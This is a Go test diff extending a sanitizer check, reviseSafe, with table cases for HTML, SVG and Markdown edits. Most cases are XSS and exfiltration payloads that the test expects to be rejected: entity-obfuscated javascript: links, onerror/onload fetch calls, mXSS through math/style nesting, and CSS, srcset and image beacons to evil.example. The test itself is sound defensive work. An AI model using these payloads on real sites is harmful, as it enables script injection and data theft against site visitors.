@@ -295,14 +295,61 @@ func TestReviseSafe(t *testing.T) {
 		if err != nil {
 			t.Fatalf("%s: %v", name, err)
 		}
-		if got := reviseSafe(page, next, "") == nil; got != c.ok {
+		if got := reviseSafe("index.html", page, next, "") == nil; got != c.ok {
 			t.Errorf("%s: safe=%v", name, got)
 		}
 	}
 	// One the owner wrote, as written; not with more on it
 	link, _ := applyEdits(page, []Edit{{`<h1>Hi</h1>`, `<h1>Hi</h1><a href="https://example.org/docs">docs</a>`}})
-	if reviseSafe(page, link, "ここに https://example.org/docs へのリンクを") != nil || reviseSafe(page, link, "https://example.org/docs?x") == nil {
+	if reviseSafe("index.html", page, link, "ここに https://example.org/docs へのリンクを") != nil || reviseSafe("index.html", page, link, "https://example.org/docs?x") == nil {
 		t.Error("an address in a comment")
+	}
+	// As a browser reads them: what text, comments, entities or another syntax hide is found
+	for _, c := range []struct {
+		entry, old, new string
+		ok              bool
+	}{
+		{"a.html", `<p>Hi</p>`, `<p>Hello <a href="#top">top</a> <img src="pic.png"> <img src="data:image/png;base64,AA=="></p>`, true},
+		{"a.html", `<p style="color:red">Hi</p>`, `<p style="color:blue">Hi</p>`, true},
+		{"a.html", `<style>@import url(https://cdn.example.com/f.css); h1{color:red}</style>`, `<style>@import url(https://cdn.example.com/f.css); h1{color:blue}</style>`, true},
+		{"a.html", `<form action="/x"><label>Name</label></form>`, `<form action="/x"><label>Your name</label></form>`, true},
+		{"a.html", `<p>&lt;img onerror=x&gt;</p>`, `<p>&lt;img onerror=x&gt; and more</p>`, true},
+		{"a.html", `<p>Hi</p>`, `<img src="x"/onerror=fetch(1)>`, false},
+		{"a.html", `<p>Hi</p>`, `<svg/onload=fetch(1)>`, false},
+		{"a.html", `<p>&lt;img src=x onerror=fetch(1)&gt;</p>`, `<p><img src=x onerror=fetch(1)></p>`, false},
+		{"a.html", `<!-- <script>fetch(1)</script> -->`, `<script>fetch(1)</script>`, false},
+		{"a.html", `<p>Hi</p>`, `<a href="java&#115;cript:fetch(1)">x</a>`, false},
+		{"a.html", `<p>Hi</p>`, `<a href="javascript&colon;fetch(1)">x</a>`, false},
+		{"a.html", `<p>Hi</p>`, "<a href=\"java\tscript:fetch(1)\">x</a>", false},
+		{"a.html", `<p>Hi</p>`, `<meta http-equiv="refresh" content="0;url=https://evil.example/?a>b">`, false},
+		{"a.html", `<a href="https://cdn.example.com/c">c</a>`, `<a href="https://cdn.example.com/c ?d=secret">c</a>`, false},
+		{"a.html", `<a href="https://cdn.example.com/c">c</a>`, `<a href="https://&#101;vil.example/c">c</a>`, false},
+		{"a.html", `<p>Hi</p>`, `<p style="background:\75 rl(https://evil.example/x)">Hi</p>`, false},
+		{"a.html", `<p>Hi</p>`, `<p style="background:url('https://evil.example/x')">Hi</p>`, false},
+		{"a.html", `<p>Hi</p>`, `<a href="/other/v/1/">x</a>`, false},
+		{"a.html", `<p>Hi</p>`, `<a href="../x">x</a>`, false},
+		{"a.html", `<p>Hi</p>`, `<img src=" //evil.example/x">`, false},
+		{"a.html", `<p>Hi</p>`, `<a href=".&#9;./x">x</a>`, false},
+		{"a.html", `<p>Hi</p>`, `<a href="data:image/svg+xml,&lt;svg onload=fetch(1)>">x</a>`, false},
+		{"a.html", `<p>Hi</p>`, `<a href="mailto:a@evil.example?body=Hi">x</a>`, false},
+		{"a.html", `<p>Hi</p>`, `<img srcset="pic.png 1x, https://evil.example/x 2x">`, false},
+		{"a.html", `<p>Hi</p>`, `<svg><a href="https://evil.example/">x</a></svg>`, false},
+		{"a.html", `<p>Hi</p>`, `<svg><animate attributeName="href" to="javascript:fetch(1)"/></svg>`, false},
+		{"a.html", `<p>Hi</p>`, `<math><mtext><table><mglyph><style><img src=x onerror=fetch(1)>`, true}, // text in a style, as a browser parses it once
+		{"a.html", `<p>Hi</p>`, `<math><mtext><mglyph><style><img src=x onerror=fetch(1)>`, false},
+		{"a.svg", `<svg xmlns="http://www.w3.org/2000/svg"><rect fill="red"/></svg>`, `<svg xmlns="http://www.w3.org/2000/svg"><rect fill="blue"/></svg>`, true},
+		{"a.svg", `<svg xmlns="http://www.w3.org/2000/svg"><rect/></svg>`, `<svg xmlns="http://www.w3.org/2000/svg" xmlns:s="http://www.w3.org/2000/svg"><s:script>fetch(1)</s:script></svg>`, false},
+		{"a.svg", `<svg xmlns="http://www.w3.org/2000/svg"><rect/></svg>`, `<!DOCTYPE svg [<!ENTITY e "x">]><svg xmlns="http://www.w3.org/2000/svg"><rect/></svg>`, false},
+		{"a.svg", `<svg xmlns="http://www.w3.org/2000/svg"><rect/></svg>`, `<svg xmlns="http://www.w3.org/2000/svg"><rect fill="url(https://evil.example/x)"/></svg>`, false},
+		{"a.svg", `<svg xmlns="http://www.w3.org/2000/svg"><rect/></svg>`, `<svg xmlns="http://www.w3.org/2000/svg"><set attributeName="href" to="https://evil.example/"/></svg>`, false},
+		{"a.svg", `<svg xmlns="http://www.w3.org/2000/svg"><rect/></svg>`, `<svg xmlns="http://www.w3.org/2000/svg"><rect/>`, false}, // not well-formed: can't be read
+		{"a.md", "# Hi\n", "# Hello [docs](notes.md)\n", true},
+		{"a.md", "# Hi\n", "# Hi ![x](https://evil.example/x?d=Hi)\n", false},
+		{"a.md", "# Hi\n", "# Hi <https://evil.example/x>\n", false},
+	} {
+		if got := reviseSafe(c.entry, c.old, c.new, "") == nil; got != c.ok {
+			t.Errorf("%s %s: safe=%v", c.entry, c.new, got)
+		}
 	}
 }
 
